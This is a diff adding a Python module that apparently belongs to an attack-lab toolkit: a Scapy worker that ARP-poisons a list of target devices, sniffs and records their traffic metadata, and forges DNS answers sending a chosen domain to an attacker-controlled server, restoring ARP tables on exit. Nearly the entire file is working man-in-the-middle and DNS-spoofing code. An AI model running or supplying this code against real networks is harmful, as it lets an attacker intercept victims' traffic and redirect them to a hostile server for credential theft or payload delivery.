@@ -1,0 +1,269 @@
+"""Scapy engine for the supervised multi-target ARP/DNS worker.
+
+Scapy is imported lazily so the controller, tests, and dry-run work without it.
+Capture stores no packets, checks the stop event every 0.5 s (shutdown works in
+traffic silence), re-resolves target MACs periodically, and restores every
+target's gateway mapping on exit.
+"""
+
+from __future__ import annotations
+
+import threading
+import time
+from dataclasses import dataclass
+from typing import Callable
+
+from ..errors import WorkerError
+from ..observe import PacketObservation
+
+
+def _load():
+    try:
+        from scapy.all import (  # type: ignore
+            ARP,
+            DNS,
+            DNSRR,
+            IP,
+            TCP,
+            UDP,
+            AsyncSniffer,
+            Ether,
+            conf,
+            get_if_hwaddr,
+            send,
+            sendp,
+            srp,
+        )
+    except ImportError as exc:  # pragma: no cover - host dependency
+        raise WorkerError(
+            "scapy is not installed (python3 -m pip install -r attacker/requirements.txt)"
+        ) from exc
+    return {
+        "ARP": ARP,
+        "DNS": DNS,
+        "DNSRR": DNSRR,
+        "IP": IP,
+        "TCP": TCP,
+        "UDP": UDP,
+        "AsyncSniffer": AsyncSniffer,
+        "Ether": Ether,
+        "conf": conf,
+        "get_if_hwaddr": get_if_hwaddr,
+        "send": send,
+        "sendp": sendp,
+        "srp": srp,
+    }
+
+
+def resolve_mac(iface: str, ip: str, timeout_s: float = 3.0) -> str:
+    scapy = _load()
+    answer, _ = scapy["srp"](
+        scapy["Ether"](dst="ff:ff:ff:ff:ff:ff") / scapy["ARP"](pdst=ip),
+        timeout=timeout_s,
+        retry=1,
+        iface=iface,
+        verbose=False,
+    )
+    for _, received in answer:
+        return str(received.hwsrc).lower()
+    raise WorkerError(f"could not resolve MAC for {ip} on {iface}; is it online?")
+
+
+def arp_restore(
+    iface: str, target_ip: str, target_mac: str, gateway_ip: str, gateway_mac: str
+) -> None:
+    scapy = _load()
+    packet = scapy["Ether"](dst=target_mac) / scapy["ARP"](
+        op=2,
+        psrc=gateway_ip,
+        pdst=target_ip,
+        hwdst=target_mac,
+        hwsrc=gateway_mac,
+    )
+    scapy["sendp"](packet, iface=iface, count=5, inter=0.2, verbose=False)
+
+
+def restore_arp_for_phone(iface: str, gateway_ip: str, phone_ip: str, phone_mac: str) -> str:
+    gateway_mac = resolve_mac(iface, gateway_ip)
+    arp_restore(iface, phone_ip, phone_mac, gateway_ip, gateway_mac)
+    return gateway_mac
+
+
+@dataclass(frozen=True)
+class ArpDnsParams:
+    iface: str
+    targets: tuple[tuple[str, str], ...]
+    gateway_ip: str
+    domain: str
+    vps_ip: str
+    arp_interval_s: float = 2.0
+    mac_recheck_interval_s: float = 30.0
+
+    @property
+    def target_ips(self) -> set[str]:
+        return {ip for ip, _ in self.targets}
+
+
+def _metadata(
+    scapy, packet, iface: str, attacker_mac: str, now: float
+) -> PacketObservation | None:
+    if not packet.haslayer(scapy["IP"]):
+        return None
+    ether = packet.getlayer(scapy["Ether"])
+    ip = packet[scapy["IP"]]
+    proto = "ip"
+    sport = dport = 0
+    if packet.haslayer(scapy["TCP"]):
+        proto = "tcp"
+        sport, dport = int(packet[scapy["TCP"]].sport), int(packet[scapy["TCP"]].dport)
+    elif packet.haslayer(scapy["UDP"]):
+        proto = "udp"
+        sport, dport = int(packet[scapy["UDP"]].sport), int(packet[scapy["UDP"]].dport)
+    src_mac = str(ether.src).lower() if ether is not None else ""
+    dst_mac = str(ether.dst).lower() if ether is not None else ""
+    # A forwarded copy leaves this host with our MAC as the Ethernet source but
+    # still carries the target's IP source, so it is forwarding evidence.
+    forwarded = bool(src_mac == attacker_mac and dst_mac != attacker_mac)
+    return PacketObservation(
+        ts=now,
+        src_ip=str(ip.src),
+        dst_ip=str(ip.dst),
+        src_mac=src_mac,
+        dst_mac=dst_mac,
+        interface=iface,
+        proto=proto,
+        sport=sport,
+        dport=dport,
+        length=int(len(packet)),
+        forwarded=forwarded,
+    )
+
+
+def run_arp_dns_attack(
+    params: ArpDnsParams,
+    stop_event: threading.Event,
+    heartbeat: Callable[[], None],
+    on_observation: Callable[[PacketObservation], None] | None = None,
+    clock=None,
+) -> None:
+    """ARP-poison every target + answer DNS for them. Restores ARP on exit."""
+    if not params.targets:
+        raise WorkerError("no targets supplied to the ARP/DNS worker")
+    scapy = _load()
+    scapy["conf"].iface = params.iface
+    scapy["conf"].verb = 0
+    attacker_mac = str(scapy["get_if_hwaddr"](params.iface)).lower()
+    gateway_mac = resolve_mac(params.iface, params.gateway_ip)
+
+    target_macs: dict[str, str] = {}
+    for target_ip, target_mac in params.targets:
+        observed = resolve_mac(params.iface, target_ip)
+        if observed != target_mac.lower():
+            raise WorkerError(
+                f"target {target_ip} MAC changed: expected {target_mac}, observed "
+                f"{observed}; restarting the attack will re-discover/re-enroll"
+            )
+        target_macs[target_ip] = target_mac.lower()
+
+    poisons = [
+        scapy["Ether"](dst=mac)
+        / scapy["ARP"](
+            op=2,
+            psrc=params.gateway_ip,
+            pdst=ip,
+            hwdst=mac,
+            hwsrc=attacker_mac,
+        )
+        for ip, mac in target_macs.items()
+    ]
+    domain = params.domain.rstrip(".").lower()
+    target_ips = set(target_macs)
+
+    def handle(packet) -> None:
+        if stop_event.is_set():
+            return
+        observation = _metadata(
+            scapy,
+            packet,
+            params.iface,
+            attacker_mac,
+            clock.now() if clock is not None else time.time(),
+        )
+        if observation is not None and on_observation is not None:
+            on_observation(observation)
+        if not (
+            packet.haslayer(scapy["DNS"])
+            and packet.haslayer(scapy["IP"])
+            and packet.haslayer(scapy["UDP"])
+        ):
+            return
+        ether = packet.getlayer(scapy["Ether"])
+        if ether is None or str(ether.dst).lower() != attacker_mac:
+            return  # only answer packets addressed to us, never forwarded copies
+        if packet[scapy["IP"]].src not in target_ips:
+            return
+        dns = packet[scapy["DNS"]]
+        if dns.qr != 0 or dns.qd is None:
+            return
+        qname = dns.qd.qname.decode("utf-8", "replace").rstrip(".").lower()
+        if qname != domain:
+            return  # everything else is forwarded unchanged by the kernel
+        spoof = (
+            scapy["IP"](src=packet[scapy["IP"]].dst, dst=packet[scapy["IP"]].src)
+            / scapy["UDP"](
+                sport=packet[scapy["UDP"]].dport, dport=packet[scapy["UDP"]].sport
+            )
+            / scapy["DNS"](
+                id=dns.id,
+                qr=1,
+                aa=1,
+                qd=dns.qd,
+                an=scapy["DNSRR"](rrname=dns.qd.qname, ttl=60, rdata=params.vps_ip),
+            )
+        )
+        scapy["send"](spoof, iface=params.iface, verbose=False)
+
+    sniffer = scapy["AsyncSniffer"](
+        iface=params.iface,
+        filter=" or ".join(f"host {ip}" for ip in target_ips) + " or udp port 53",
+        prn=handle,
+        store=False,
+    )
+    sniffer.start()
+    last_send = 0.0
+    last_mac_check = time.monotonic()
+    try:
+        while not stop_event.is_set():
+            now = time.monotonic()
+            if now - last_send >= params.arp_interval_s:
+                for poison in poisons:
+                    scapy["sendp"](poison, iface=params.iface, verbose=False)
+                last_send = now
+                heartbeat()
+            if now - last_mac_check >= params.mac_recheck_interval_s:
+                for target_ip, expected_mac in target_macs.items():
+                    observed = resolve_mac(params.iface, target_ip)
+                    if observed != expected_mac:
+                        raise WorkerError(
+                            f"target {target_ip} MAC changed to {observed}; stopping "
+                            "before poisoning a different device"
+                        )
+                last_mac_check = now
+            stop_event.wait(0.5)
+            heartbeat()
+    finally:
+        try:
+            sniffer.stop()
+        except Exception:  # noqa: BLE001 - cleanup best effort
+            pass
+        for target_ip, target_mac in target_macs.items():
+            try:
+                arp_restore(
+                    params.iface,
+                    target_ip,
+                    target_mac,
+                    params.gateway_ip,
+                    gateway_mac,
+                )
+            except Exception:  # noqa: BLE001 - restore remaining targets
+                continue
